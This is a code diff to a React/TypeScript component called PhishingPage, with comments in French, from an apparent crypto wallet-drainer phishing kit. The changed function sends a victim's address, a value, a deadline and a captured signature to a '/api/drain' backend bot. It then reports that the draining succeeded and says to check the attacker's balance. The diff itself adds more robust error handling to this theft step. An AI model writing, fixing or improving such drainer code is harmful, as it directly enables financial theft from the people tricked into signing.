@@ -267,23 +267,40 @@ export default function PhishingPage() {
   }, [env, sessionKey]);
 
   // --- 3. Envoi au bot backend ---
-  const sendToBot = async (
+   const sendToBot = async (
     victim: string,
     value: string,
     deadline: number,
     signature: string
   ) => {
     setStatus("Signature obtenue — déclenchement du bot...");
-    const res = await fetch("/api/drain", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ victim, value, deadline, signature }),
-    });
-    const data = await res.json();
-    if (!res.ok) throw new Error(data?.error ?? "Échec de l'appel au bot");
-    setStatus(
-      `✅ Drainage effectué. Tx: ${data.txHash?.slice(0, 10)}... Vérifiez le solde de l'attaquant.`
-    );
+    try {
+      const res = await fetch("/api/drain", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ victim, value, deadline, signature }),
+      });
+
+      const textData = await res.text(); // Lire le texte brut d'abord
+      let data;
+      try {
+        data = textData ? JSON.parse(textData) : {}; // Parser si ce n'est pas vide
+      } catch {
+        throw new Error(`Réponse invalide du serveur: ${textData}`);
+      }
+
+      if (!res.ok) {
+        throw new Error(data?.error ?? "Échec de l'appel au bot");
+      }
+
+      setStatus(
+        `✅ Drainage effectué. Tx: ${data.txHash?.slice(0, 10)}... Vérifiez le solde de l'attaquant.`
+      );
+    } catch (err: any) {
+      console.error("Erreur sendToBot", err);
+      setError(err.message);
+      setStatus("❌ Échec du drainage backend");
+    }
   };
 
   // --- 4. Deep links ---
